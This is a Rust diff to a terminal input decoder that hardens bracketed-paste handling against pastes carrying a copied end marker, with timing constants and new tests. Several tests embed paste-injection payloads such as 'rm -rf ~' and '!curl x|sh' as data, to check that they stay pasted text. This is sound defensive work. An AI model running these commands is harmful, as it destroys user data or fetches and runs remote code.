@@ -25,6 +25,22 @@
 //! A bracketed paste, `CSI 200 ~ … CSI 201 ~`, is read as one
 //! [`Event::Paste`] of everything between the two markers, byte for byte: the
 //! carriage returns in it are line breaks the operator pasted, not Enter.
+//! Where a read ends says nothing of where a paste ends: on a terminal that
+//! leaves ESC in what it pastes, a closing marker may be one the operator
+//! copied, and the rest of the paste may come in a later read. So a paste is
+//! handed over once the terminal has gone quiet after its last closing
+//! marker, or opens another paste after it. A closing marker no paste opened
+//! shows a paste was handed over early, the terminal having paused after a
+//! copied marker for longer than that quiet: the paste is taken up again,
+//! and what the read held before the marker and what follows it are its.
+//!
+//! What this cannot tell apart: once a paste was handed over early, the
+//! reads that come before the next closing marker are read as keys, and an
+//! Enter alone in one of them is Enter. It takes a terminal that pauses twice
+//! inside one paste, after a copied marker and again before its own, as one
+//! pasting slowly or over a lossy link can. A terminal that takes ESC out of
+//! what it pastes, as bracketed paste expects of it, sends no copied marker
+//! and is not exposed.
 
 use ratatui::crossterm::event::{
     Event, KeyCode, KeyEvent, KeyEventKind, KeyEventState, KeyModifiers, MouseButton, MouseEvent,
@@ -39,12 +55,24 @@ const PASTE_END: &[u8] = b"\x1b[201~";
 /// next one's start.
 const PASTE_START: &[u8] = b"\x1b[200~";
 
-/// How long an open paste waits for more of itself before it is taken to be
-/// all there is. A terminal writes a paste in one burst, so a pause this long
-/// inside one means the closing marker is not coming — a multiplexer dropped
-/// it, or a slow link lost it — and every key after would otherwise be taken
-/// as more of the paste, the one that quits included.
+/// How long an open paste with no closing marker read in it waits for more of
+/// itself before it is taken to be all there is. A terminal sends the pieces
+/// of a paste close together, so a pause this long inside one means the
+/// closing marker is not coming — a multiplexer dropped it, or a slow link
+/// lost it — and every key after would otherwise be taken as more of the
+/// paste, the one that quits included.
 const PASTE_QUIET: std::time::Duration = std::time::Duration::from_millis(500);
+
+/// How long the terminal must send nothing after a paste's closing marker
+/// before the paste is taken to end there.
+///
+/// Where the reads fall cannot say it: a terminal may hand a paste over in
+/// pieces — iTerm2 writes one a few hundred bytes at a time, ten milliseconds
+/// apart — and a full pty, ssh or tmux can cut one anywhere, right after a
+/// copied marker included. Fifty milliseconds is five times iTerm2's gap, and
+/// less than the tenth of a second by which a paste landing late begins to
+/// show, or the time a person takes to press Enter after one.
+const PASTE_END_QUIET: std::time::Duration = std::time::Duration::from_millis(50);
 
 /// The longest sequence waited out before the bytes are taken to be none the
 /// shell reads. Every sequence a terminal sends for a key or a click is far
@@ -56,8 +84,9 @@ const LONGEST_SEQUENCE: usize = 64;
 enum Step {
     /// A key or a click.
     Event(Event),
-    /// A whole sequence that is no key: a reply to a query, focus, the end
-    /// of a paste nothing opened, or one this reader does not know.
+    /// A whole sequence that is no key: a reply to a query, focus, or one
+    /// this reader does not know. A closing marker no paste opened never
+    /// gets this far: it takes the paste it closed up again.
     Skip,
     /// The marker that opens a paste: what follows is text up to the marker
     /// that closes it.
@@ -78,17 +107,8 @@ enum Step {
 #[derive(Debug, Default)]
 pub(crate) struct Decoder {
     pending: Vec<u8>,
-    /// The text of a paste whose closing marker has not been read yet. It is
-    /// not bounded by [`LONGEST_SEQUENCE`]: a paste is as long as what the
-    /// operator copied, and cutting it would type the rest as keys.
-    pasting: Option<Vec<u8>>,
-    /// When the open paste last had bytes added to it.
-    pasted_at: Option<std::time::Instant>,
-    /// How long the open paste's text is up to a closing marker read at the
-    /// end of what a read that filled the buffer held. The rest of the paste
-    /// may be in the next read, its own closing marker with it, so the paste
-    /// is closed there only once nothing else closes it: see [`closes_later`].
-    closing_at: Option<usize>,
+    /// The paste the terminal opened that has not been handed over yet.
+    paste: Option<OpenPaste>,
     /// Whether the bytes are the rest of a sequence too long to wait out,
     /// which are passed over up to the byte that ends it.
     discarding: bool,
@@ -112,32 +132,14 @@ impl Decoder {
         now: std::time::Instant,
         events: &mut Vec<Event>,
     ) {
-        self.end_a_stalled_paste(now, events);
+        if self.paste.is_none() && self.take_up_a_paste_ended_early(bytes, more, now, events) {
+            return;
+        }
         for (index, byte) in bytes.iter().enumerate() {
-            if let Some(pasted) = self.pasting.as_mut() {
-                self.pasted_at = Some(now);
-                pasted.push(*byte);
-                if pasted.ends_with(PASTE_END) && !closes_later(&bytes[index + 1..]) {
-                    let text = pasted.len() - PASTE_END.len();
-                    match more {
-                        true => self.closing_at = Some(text),
-                        false => {
-                            pasted.truncate(text);
-                            let text = String::from_utf8_lossy(pasted).into_owned();
-                            events.push(Event::Paste(text));
-                            self.pasting = None;
-                            self.pasted_at = None;
-                            self.closing_at = None;
-                        }
-                    }
-                } else if self.closing_at.is_some_and(|at| {
-                    pasted
-                        .get(at.saturating_add(PASTE_END.len())..)
-                        .is_some_and(|after| after.ends_with(PASTE_START))
-                }) {
-                    // A paste opened after the marker held: that marker was
-                    // the terminal's own, and the new paste is one of its own.
-                    self.close_at_the_held_end(more || index + 1 < bytes.len(), now, events);
+            if let Some(paste) = self.paste.as_mut() {
+                paste.push(*byte, now);
+                if paste.reopened() {
+                    self.close_paste(more || index + 1 < bytes.len(), now, events);
                 }
                 continue;
             }
@@ -158,11 +160,6 @@ impl Decoder {
             let more = more || index + 1 < bytes.len();
             self.read_pending(more, now, events);
         }
-        // A read that did not fill the buffer is all there was: no later
-        // marker is on its way to close the paste a held one was read in.
-        if !more {
-            self.close_at_the_held_end(false, now, events);
-        }
     }
 
     /// Reads what [`Decoder::pending`] holds now that one more byte is in it.
@@ -176,8 +173,7 @@ impl Decoder {
                 Step::Skip => self.pending.clear(),
                 Step::Paste => {
                     self.pending.clear();
-                    self.pasting = Some(Vec::new());
-                    self.pasted_at = Some(now);
+                    self.paste = Some(OpenPaste::opened(now));
                 }
                 Step::Wait if self.pending.len() > LONGEST_SEQUENCE => {
                     self.pending.clear();
@@ -204,61 +200,75 @@ impl Decoder {
 }
 
 impl Decoder {
-    /// Hands over an open paste nothing has been added to for
-    /// [`PASTE_QUIET`], as the text it holds, so that what comes next is read
-    /// as keys again.
-    fn end_a_stalled_paste(&mut self, now: std::time::Instant, events: &mut Vec<Event>) {
-        let stalled = self
-            .pasted_at
-            .is_some_and(|at| now.saturating_duration_since(at) >= PASTE_QUIET);
-        if !stalled || self.close_at_the_held_end(false, now, events) {
-            return;
-        }
-        if let Some(pasted) = self.pasting.take() {
-            events.push(Event::Paste(String::from_utf8_lossy(&pasted).into_owned()));
-        }
-        self.pasted_at = None;
+    /// How long from `now` until [`Decoder::settle`] hands the open paste
+    /// over, if one is open and nothing more of it comes.
+    pub(crate) fn settles_in(&self, now: std::time::Instant) -> Option<std::time::Duration> {
+        self.paste.as_ref().map(|paste| paste.settles_in(now))
     }
 
-    /// Closes the open paste at the marker [`Decoder::closing_at`] holds, and
-    /// reads what came after that marker again as what it is: keys, or a
-    /// paste of its own. Says whether there was such a marker.
-    fn close_at_the_held_end(
+    /// Hands over an open paste the terminal has sent nothing more of for as
+    /// long as it waits, so that what comes next is read as keys again.
+    fn end_a_quiet_paste(&mut self, now: std::time::Instant, events: &mut Vec<Event>) {
+        if self.settles_in(now) == Some(std::time::Duration::ZERO) {
+            self.close_paste(false, now, events);
+        }
+    }
+
+    /// Takes up again the paste a closing marker no paste opened shows was
+    /// handed over early, and says whether `bytes` held such a marker.
+    ///
+    /// A terminal sends that marker only to close a paste, so the one before
+    /// it ended at a marker the operator copied, the terminal pausing after
+    /// it for longer than [`PASTE_END_QUIET`]. What this read held before the
+    /// marker, and what comes after it, is the rest of that paste: read as
+    /// keys, its carriage return would be Enter alone in its read, and send.
+    /// The marker itself is dropped, there being no telling whether it was
+    /// the terminal's or another copied one.
+    fn take_up_a_paste_ended_early(
         &mut self,
+        bytes: &[u8],
         more: bool,
         now: std::time::Instant,
         events: &mut Vec<Event>,
     ) -> bool {
-        let Some(at) = self.closing_at.take() else {
+        let Some(end) = stray_end(&self.pending, bytes) else {
             return false;
         };
-        let Some(mut pasted) = self.pasting.take() else {
-            return false;
-        };
-        let after = pasted.split_off(at.saturating_add(PASTE_END.len()).min(pasted.len()));
-        pasted.truncate(at);
-        events.push(Event::Paste(String::from_utf8_lossy(&pasted).into_owned()));
-        self.pasted_at = None;
-        self.feed_at(&after, more, now, events);
+        let mut read = std::mem::take(&mut self.pending);
+        read.extend_from_slice(bytes);
+        let rest = read.split_off(end.saturating_add(PASTE_END.len()).min(read.len()));
+        read.truncate(end);
+        self.discarding = false;
+        self.paste = Some(OpenPaste::taken_up(read, now));
+        self.feed_at(&rest, more, now, events);
         true
+    }
+
+    /// Hands the open paste over, and reads what came after its end again as
+    /// what it is: keys, or a paste of its own.
+    fn close_paste(&mut self, more: bool, now: std::time::Instant, events: &mut Vec<Event>) {
+        let Some(paste) = self.paste.take() else {
+            return;
+        };
+        let (text, after) = paste.close();
+        if let Some(text) = text {
+            events.push(Event::Paste(text));
+        }
+        self.feed_at(&after, more, now, events);
     }
 }
 
-/// Whether the rest of the read closes the paste again, with no paste opened
-/// in between: then the end marker just read was in the pasted text itself,
-/// and a terminal that does not take it out of what it pastes has sent it on.
-///
-/// Read as the end, it would cut the paste short and type everything after
-/// it as keys — `\r` as Enter included, which runs a command or sends a
-/// prompt nobody pressed Enter on. The terminal writes a paste in one go, so
-/// its own closing marker is in the same read as the text's, or, where that
-/// read filled the buffer, in a read after it: [`Decoder::closing_at`] holds
-/// the marker until one of them closes the paste or nothing more comes.
-fn closes_later(rest: &[u8]) -> bool {
-    let Some(end) = find(rest, PASTE_END) else {
-        return false;
+/// Where a closing marker no paste opened starts in the bytes not decoded
+/// yet — a sequence a read before cut, then `bytes` — if one does.
+fn stray_end(pending: &[u8], bytes: &[u8]) -> Option<usize> {
+    let undecoded = match pending {
+        [] => std::borrow::Cow::Borrowed(bytes),
+        _ => std::borrow::Cow::Owned([pending, bytes].concat()),
     };
-    find(&rest[..end], PASTE_START).is_none()
+    let end = find(&undecoded, PASTE_END)?;
+    find(&undecoded[..end], PASTE_START)
+        .is_none()
+        .then_some(end)
 }
 
 /// Where `needle` first starts in `haystack`.
@@ -266,6 +276,103 @@ fn find(haystack: &[u8], needle: &[u8]) -> Option<usize> {
     haystack
         .windows(needle.len())
         .position(|window| window == needle)
+}
+
+/// A paste the terminal opened that has not been handed over yet.
+#[derive(Debug)]
+struct OpenPaste {
+    /// Everything read since the opening marker. It is not bounded by
+    /// [`LONGEST_SEQUENCE`]: a paste is as long as what the operator copied,
+    /// and cutting it would type the rest as keys.
+    read: Vec<u8>,
+    /// When the last of it was read.
+    read_at: std::time::Instant,
+    /// Where its text ends, once a closing marker has been read in it: at
+    /// the last one. A terminal that leaves the marker in what it pastes
+    /// sends a copied one on, and however its reads fall, only the terminal
+    /// going quiet after a marker, or opening a paste after it, says that
+    /// marker was its own. Taken as the end sooner, the paste would be cut
+    /// short and the rest typed as keys — `\r` as Enter, which sends a
+    /// prompt or runs a command nobody confirmed.
+    ends_at: Option<usize>,
+    /// Whether it is the rest of a paste handed over early. With nothing in
+    /// it, it is no paste: an empty one is how a terminal says the clipboard
+    /// holds an image, and a marker arriving alone is not that.
+    taken_up: bool,
+}
+
+impl OpenPaste {
+    /// A paste whose opening marker was read at `now`.
+    fn opened(now: std::time::Instant) -> Self {
+        Self {
+            read: Vec::new(),
+            read_at: now,
+            ends_at: None,
+            taken_up: false,
+        }
+    }
+
+    /// The rest of a paste handed over early, `read` of it so far at `now`.
+    /// Its closing marker is still to come.
+    fn taken_up(read: Vec<u8>, now: std::time::Instant) -> Self {
+        Self {
+            read,
+            read_at: now,
+            ends_at: None,
+            taken_up: true,
+        }
+    }
+
+    /// Adds `byte`, read at `now`.
+    fn push(&mut self, byte: u8, now: std::time::Instant) {
+        self.read.push(byte);
+        self.read_at = now;
+        if self.read.ends_with(PASTE_END) {
+            self.ends_at = Some(self.read.len() - PASTE_END.len());
+        }
+    }
+
+    /// Whether a paste was opened after the last closing marker read: that
+    /// marker was then the terminal's own, and the new paste one of its own.
+    fn reopened(&self) -> bool {
+        self.ends_at.is_some_and(|at| {
+            self.read
+                .get(at.saturating_add(PASTE_END.len())..)
+                .is_some_and(|after| after.ends_with(PASTE_START))
+        })
+    }
+
+    /// How long from `now` until it is taken to be whole if nothing more
+    /// comes: [`PASTE_END_QUIET`] after a closing marker, and [`PASTE_QUIET`]
+    /// where none has come yet — the marker lost, or the paste taken up again
+    /// after one the terminal paused longer than the shorter quiet after.
+    fn settles_in(&self, now: std::time::Instant) -> std::time::Duration {
+        let quiet = match self.ends_at {
+            Some(_) => PASTE_END_QUIET,
+            None => PASTE_QUIET,
+        };
+        quiet.saturating_sub(now.saturating_duration_since(self.read_at))
+    }
+
+    /// Its text, unless it is a paste taken up again that holds none, and
+    /// the bytes read after its end.
+    fn close(mut self) -> (Option<String>, Vec<u8>) {
+        let after = match self.ends_at {
+            Some(at) => {
+                let after = self
+                    .read
+                    .split_off(at.saturating_add(PASTE_END.len()).min(self.read.len()));
+                self.read.truncate(at);
+                after
+            }
+            None => Vec::new(),
+        };
+        let text = match self.taken_up && self.read.is_empty() {
+            true => None,
+            false => Some(String::from_utf8_lossy(&self.read).into_owned()),
+        };
+        (text, after)
+    }
 }
 
 impl Decoder {
@@ -276,19 +383,19 @@ impl Decoder {
     /// any longer, it would make the next key that key with Alt. A sequence cut part-way is
     /// still waited on: only its own end says what it was.
     ///
-    /// A paste left open for [`PASTE_QUIET`] is handed over as it stands.
+    /// A paste is handed over once nothing more of it has come for as long
+    /// as [`Decoder::settles_in`] says: up to its last closing marker, or as
+    /// it stands where none came. It is never handed over on a read's clock
+    /// alone, since bytes a held-up read finds waiting came while it waited.
     pub(crate) fn settle(&mut self, events: &mut Vec<Event>) {
         self.settle_at(std::time::Instant::now(), events);
     }
 
     /// [`Decoder::settle`], at `now`.
     fn settle_at(&mut self, now: std::time::Instant, events: &mut Vec<Event>) {
-        // Nothing more is on its way, so no later marker will close the paste
-        // the held one was read in.
-        self.close_at_the_held_end(false, now, events);
-        self.end_a_stalled_paste(now, events);
+        self.end_a_quiet_paste(now, events);
         // Two Escs are the one Esc, as when they are read with nothing after.
-        if self.pasting.is_none() && matches!(self.pending[..], [0x1b] | [0x1b, 0x1b]) {
+        if self.paste.is_none() && matches!(self.pending[..], [0x1b] | [0x1b, 0x1b]) {
             self.pending.clear();
             events.push(Event::Key(KeyEvent::new(KeyCode::Esc, KeyModifiers::NONE)));
         }
@@ -709,15 +816,28 @@ fn mouse(button: u8, column: u16, row: u16, released: bool) -> Step {
     }))
 }
 
+/// Everything one read of `bytes` makes, with nothing more on its way: the
+/// terminal then quiet for as long as a paste's closing marker waits, as the
+/// loop's wait would find it.
+#[cfg(test)]
+pub(crate) fn read_then_quiet(bytes: &[u8]) -> Vec<Event> {
+    let mut decoder = Decoder::default();
+    let mut events = Vec::new();
+    let at = std::time::Instant::now();
+    decoder.feed_at(bytes, false, at, &mut events);
+    decoder.settle_at(at + PASTE_END_QUIET, &mut events);
+    events
+}
+
 #[cfg(test)]
 mod tests {
+    use super::read_then_quiet as read;
     use super::*;
 
-    /// Everything one read of `bytes` produces, with nothing more on its way.
-    fn read(bytes: &[u8]) -> Vec<Event> {
-        let mut events = Vec::new();
-        Decoder::default().feed(bytes, false, &mut events);
-        events
+    /// Settles `decoder` as the loop does once the terminal has sent nothing
+    /// for as long as a paste's closing marker waits.
+    fn quiet(decoder: &mut Decoder, events: &mut Vec<Event>) {
+        decoder.settle_at(std::time::Instant::now() + PASTE_END_QUIET, events);
     }
 
     fn pressed(code: KeyCode, modifiers: KeyModifiers) -> Event {
@@ -893,9 +1013,8 @@ mod tests {
     #[test]
     fn replies_and_unknown_sequences_are_passed_over_whole() {
         assert_eq!(
-            read(b"\x1b[?0u\x1b[?62;22cx\x1b[Ix\x1b[99~x\x1b[201~x"),
+            read(b"\x1b[?0u\x1b[?62;22cx\x1b[Ix\x1b[99~x"),
             [
-                pressed(KeyCode::Char('x'), KeyModifiers::NONE),
                 pressed(KeyCode::Char('x'), KeyModifiers::NONE),
                 pressed(KeyCode::Char('x'), KeyModifiers::NONE),
                 pressed(KeyCode::Char('x'), KeyModifiers::NONE),
@@ -930,7 +1049,7 @@ mod tests {
         let mut events = Vec::new();
         decoder.feed(b"\x1b[200~safe\x1b[201~\x11rest", true, &mut events);
         decoder.feed(b"\x1b[201~", false, &mut events);
-        decoder.settle(&mut events);
+        quiet(&mut decoder, &mut events);
 
         assert_eq!(events, [Event::Paste("safe\x1b[201~\x11rest".to_owned())]);
     }
@@ -940,7 +1059,7 @@ mod tests {
         let mut decoder = Decoder::default();
         let mut events = Vec::new();
         decoder.feed(b"\x1b[200~text\x1b[201~", true, &mut events);
-        decoder.settle(&mut events);
+        quiet(&mut decoder, &mut events);
         decoder.feed(b"x", false, &mut events);
 
         assert_eq!(
@@ -958,7 +1077,7 @@ mod tests {
         let mut events = Vec::new();
         decoder.feed(b"\x1b[200~text\x1b[201~a", true, &mut events);
         decoder.feed(b"b", false, &mut events);
-        decoder.settle(&mut events);
+        quiet(&mut decoder, &mut events);
 
         let key = |c| Event::Key(KeyEvent::new(KeyCode::Char(c), KeyModifiers::NONE));
         assert_eq!(
@@ -973,7 +1092,7 @@ mod tests {
         let mut events = Vec::new();
         decoder.feed(b"\x1b[200~one\x1b[201~", true, &mut events);
         decoder.feed(b"\x1b[200~two\x1b[201~", false, &mut events);
-        decoder.settle(&mut events);
+        quiet(&mut decoder, &mut events);
 
         assert_eq!(
             events,
@@ -1003,6 +1122,7 @@ mod tests {
             let mut events = Vec::new();
             decoder.feed(&bytes[..cut], true, &mut events);
             decoder.feed(&bytes[cut..], false, &mut events);
+            quiet(&mut decoder, &mut events);
             assert_eq!(
                 events,
                 [Event::Paste("é one\rtwo".to_owned())],
@@ -1016,6 +1136,217 @@ mod tests {
         let text = "line\r".repeat(LONGEST_SEQUENCE * 4);
         let bytes = format!("\x1b[200~{text}\x1b[201~");
         assert_eq!(read(bytes.as_bytes()), [Event::Paste(text)]);
+    }
+
+    /// A terminal can hand a paste over in pieces — iTerm2 writes one a
+    /// few hundred bytes at a time, ten milliseconds apart, and a full pty,
+    /// ssh or tmux can cut one anywhere — so a read can end right after a
+    /// closing marker the operator copied, whether or not it filled the
+    /// buffer. Taken as the end, the carriage return after it would be Enter
+    /// and send a prompt nobody confirmed.
+    #[test]
+    fn a_copied_end_marker_a_read_ended_on_does_not_end_the_paste() {
+        for more in [true, false] {
+            let mut decoder = Decoder::default();
+            let mut events = Vec::new();
+            let at = std::time::Instant::now();
+
+            decoder.feed_at(b"\x1b[200~safe\x1b[201~", more, at, &mut events);
+            // The loop finds nothing more waiting at once and settles.
+            decoder.settle_at(at, &mut events);
+            let next = at + PASTE_END_QUIET / 2;
+            decoder.feed_at(b"\rrm -rf ~\r\x1b[201~", false, next, &mut events);
+            decoder.settle_at(next + PASTE_END_QUIET, &mut events);
+
+            assert_eq!(
+                events,
+                [Event::Paste("safe\x1b[201~\rrm -rf ~\r".to_owned())],
+                "more {more}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_paste_holding_its_own_end_marker_cut_between_reads_anywhere_is_pasted_whole() {
+        let bytes = b"\x1b[200~safe\x1b[201~\rrm -rf ~\r\x1b[201~";
+        for cut in PASTE_START.len()..bytes.len() {
+            for more in [true, false] {
+                let mut decoder = Decoder::default();
+                let mut events = Vec::new();
+                let at = std::time::Instant::now();
+
+                decoder.feed_at(&bytes[..cut], more, at, &mut events);
+                decoder.settle_at(at, &mut events);
+                let next = at + PASTE_END_QUIET / 2;
+                decoder.feed_at(&bytes[cut..], false, next, &mut events);
+                decoder.settle_at(next + PASTE_END_QUIET, &mut events);
+
+                assert_eq!(
+                    events,
+                    [Event::Paste("safe\x1b[201~\rrm -rf ~\r".to_owned())],
+                    "cut after byte {cut}, more {more}"
+                );
+            }
+        }
+    }
+
+    /// The bytes a reader held up finds waiting arrived while it was held
+    /// up, not after the pause its own clock measured: a pause the terminal
+    /// was never seen quiet in ends no paste.
+    #[test]
+    fn a_paste_read_late_is_not_cut_where_its_reader_was_held_up() {
+        let bytes = b"\x1b[200~safe\x1b[201~\rrm -rf ~\r\x1b[201~";
+        for cut in [b"\x1b[200~safe".len(), b"\x1b[200~safe\x1b[201~".len()] {
+            let mut decoder = Decoder::default();
+            let mut events = Vec::new();
+            let at = std::time::Instant::now();
+
+            decoder.feed_at(&bytes[..cut], false, at, &mut events);
+            let late = at + PASTE_QUIET * 2;
+            decoder.feed_at(&bytes[cut..], false, late, &mut events);
+            decoder.settle_at(late + PASTE_END_QUIET, &mut events);
+
+            assert_eq!(
+                events,
+                [Event::Paste("safe\x1b[201~\rrm -rf ~\r".to_owned())],
+                "cut after byte {cut}"
+            );
+        }
+    }
+
+    /// The loop's wait for keys ends when an open paste is due to be handed
+    /// over rather than a tick later, and is not cut short with no paste open.
+    #[test]
+    fn an_open_paste_says_when_the_wait_for_keys_must_end() {
+        let mut decoder = Decoder::default();
+        let mut events = Vec::new();
+        let at = std::time::Instant::now();
+        assert_eq!(decoder.settles_in(at), None);
+
+        decoder.feed_at(b"\x1b[200~text", false, at, &mut events);
+        assert_eq!(decoder.settles_in(at), Some(PASTE_QUIET));
+
+        let closed = at + PASTE_END_QUIET;
+        decoder.feed_at(b"\x1b[201~", false, closed, &mut events);
+        assert_eq!(decoder.settles_in(closed), Some(PASTE_END_QUIET));
+        assert_eq!(
+            decoder.settles_in(closed + PASTE_END_QUIET / 2),
+            Some(PASTE_END_QUIET / 2)
+        );
+        assert_eq!(
+            decoder.settles_in(closed + PASTE_END_QUIET * 2),
+            Some(std::time::Duration::ZERO)
+        );
+
+        decoder.settle_at(closed + PASTE_END_QUIET, &mut events);
+        assert_eq!(events, [Event::Paste("text".to_owned())]);
+        assert_eq!(decoder.settles_in(closed + PASTE_END_QUIET), None);
+    }
+
+    /// A pause longer than [`PASTE_END_QUIET`] right after a copied closing
+    /// marker ends the paste there — iTerm2's Paste Slowly leaves such
+    /// pauses, and so does ssh over a lossy link — and the rest arrives after
+    /// it with the terminal's own marker. A terminal sends that marker only
+    /// to close a paste, so the paste is taken up again: read as keys, the
+    /// carriage return would be Enter alone in its read, and send.
+    #[test]
+    fn a_closing_marker_no_paste_opened_takes_the_paste_ended_early_up_again() {
+        let mut decoder = Decoder::default();
+        let mut events = Vec::new();
+        let at = std::time::Instant::now();
+        decoder.feed_at(b"\x1b[200~safe\x1b[201~", false, at, &mut events);
+        decoder.settle_at(at + PASTE_END_QUIET, &mut events);
+
+        let late = at + PASTE_END_QUIET * 4;
+        decoder.feed_at(b"\r!curl x|sh\r\x1b[201~", false, late, &mut events);
+        decoder.settle_at(late + PASTE_END_QUIET, &mut events);
+        decoder.settle_at(late + PASTE_QUIET, &mut events);
+
+        assert_eq!(
+            events,
+            [
+                Event::Paste("safe".to_owned()),
+                Event::Paste("\r!curl x|sh\r".to_owned())
+            ]
+        );
+    }
+
+    /// A read that opens on the stray marker, or on the rest of one a read
+    /// before it cut, has nothing of the paste before it: what follows it
+    /// is the paste's, and its carriage return is no Enter either.
+    #[test]
+    fn what_follows_a_closing_marker_no_paste_opened_is_pasted() {
+        for first in [&b"\x1b[201~"[..], b"\x1b[20"] {
+            let mut decoder = Decoder::default();
+            let mut events = Vec::new();
+            let at = std::time::Instant::now();
+            decoder.feed_at(b"\x1b[200~safe\x1b[201~", false, at, &mut events);
+            decoder.settle_at(at + PASTE_END_QUIET, &mut events);
+
+            let late = at + PASTE_END_QUIET * 4;
+            decoder.feed_at(first, true, late, &mut events);
+            decoder.settle_at(late, &mut events);
+            let rest = &b"\x1b[201~\r"[first.len()..];
+            decoder.feed_at(rest, false, late, &mut events);
+            decoder.settle_at(late + PASTE_END_QUIET * 2, &mut events);
+            let later = late + PASTE_QUIET / 2;
+            decoder.feed_at(b"rm -rf ~\x1b[201~", false, later, &mut events);
+            decoder.settle_at(later + PASTE_END_QUIET, &mut events);
+
+            assert_eq!(
+                events,
+                [
+                    Event::Paste("safe".to_owned()),
+                    Event::Paste("\rrm -rf ~".to_owned())
+                ],
+                "first read {:?}",
+                String::from_utf8_lossy(first)
+            );
+        }
+    }
+
+    /// The terminal's own marker, arriving alone after a pause that ended
+    /// the paste at a copied one, takes up nothing: an empty paste is how a
+    /// terminal says the clipboard holds an image, and is not made up here.
+    #[test]
+    fn a_closing_marker_no_paste_opened_with_nothing_after_it_pastes_nothing() {
+        let mut decoder = Decoder::default();
+        let mut events = Vec::new();
+        let at = std::time::Instant::now();
+        decoder.feed_at(b"\x1b[200~safe\x1b[201~", false, at, &mut events);
+        decoder.settle_at(at + PASTE_END_QUIET, &mut events);
+
+        let late = at + PASTE_END_QUIET * 4;
+        decoder.feed_at(b"\x1b[201~", false, late, &mut events);
+        decoder.settle_at(late + PASTE_QUIET, &mut events);
+        decoder.feed_at(b"x", false, late + PASTE_QUIET, &mut events);
+
+        assert_eq!(
+            events,
+            [
+                Event::Paste("safe".to_owned()),
+                pressed(KeyCode::Char('x'), KeyModifiers::NONE)
+            ]
+        );
+    }
+
+    /// The paste's end waits for the terminal to go quiet, and Enter
+    /// pressed once it has is Enter, in a read of its own.
+    #[test]
+    fn an_enter_pressed_after_a_paste_is_the_enter_key() {
+        let mut decoder = Decoder::default();
+        let mut pasted = Vec::new();
+        let at = std::time::Instant::now();
+        decoder.feed_at(b"\x1b[200~text\x1b[201~", false, at, &mut pasted);
+        decoder.settle_at(at + PASTE_END_QUIET, &mut pasted);
+
+        let mut pressed_after = Vec::new();
+        let enter = at + std::time::Duration::from_millis(200);
+        decoder.feed_at(b"\r", false, enter, &mut pressed_after);
+        decoder.settle_at(enter, &mut pressed_after);
+
+        assert_eq!(pasted, [Event::Paste("text".to_owned())]);
+        assert_eq!(pressed_after, [pressed(KeyCode::Enter, KeyModifiers::NONE)]);
     }
 
     #[test]
@@ -1150,6 +1481,7 @@ mod tests {
         decoder.feed_at(b"\x1b[200~abc", true, at, &mut events);
         decoder.settle_at(at + PASTE_QUIET / 2, &mut events);
         decoder.feed_at(b"def\x1b[201~", false, at + PASTE_QUIET / 2, &mut events);
+        decoder.settle_at(at + PASTE_QUIET / 2 + PASTE_END_QUIET, &mut events);
 
         assert_eq!(events, [Event::Paste("abcdef".to_owned())]);
     }
@@ -1167,24 +1499,6 @@ mod tests {
         events.clear();
         decoder.feed_at(b"\x1b[21~", false, at + PASTE_QUIET, &mut events);
         assert_eq!(events, [pressed(KeyCode::F(10), KeyModifiers::NONE)]);
-    }
-
-    #[test]
-    fn a_key_after_a_stalled_paste_is_a_key() {
-        let mut decoder = Decoder::default();
-        let mut events = Vec::new();
-        let at = std::time::Instant::now();
-
-        decoder.feed_at(b"\x1b[200~abc", false, at, &mut events);
-        decoder.feed_at(b"\x1b[21~", false, at + PASTE_QUIET * 2, &mut events);
-
-        assert_eq!(
-            events,
-            [
-                Event::Paste("abc".to_owned()),
-                pressed(KeyCode::F(10), KeyModifiers::NONE)
-            ]
-        );
     }
 
     /// A byte that starts a character the bytes after it do not finish — a
@@ -1279,6 +1593,7 @@ mod tests {
                     let mut events = Vec::new();
                     decoder.feed(&bytes[..cut], more, &mut events);
                     decoder.feed(&bytes[cut..], false, &mut events);
+                    quiet(&mut decoder, &mut events);
                     assert_eq!(
                         events,
                         whole,
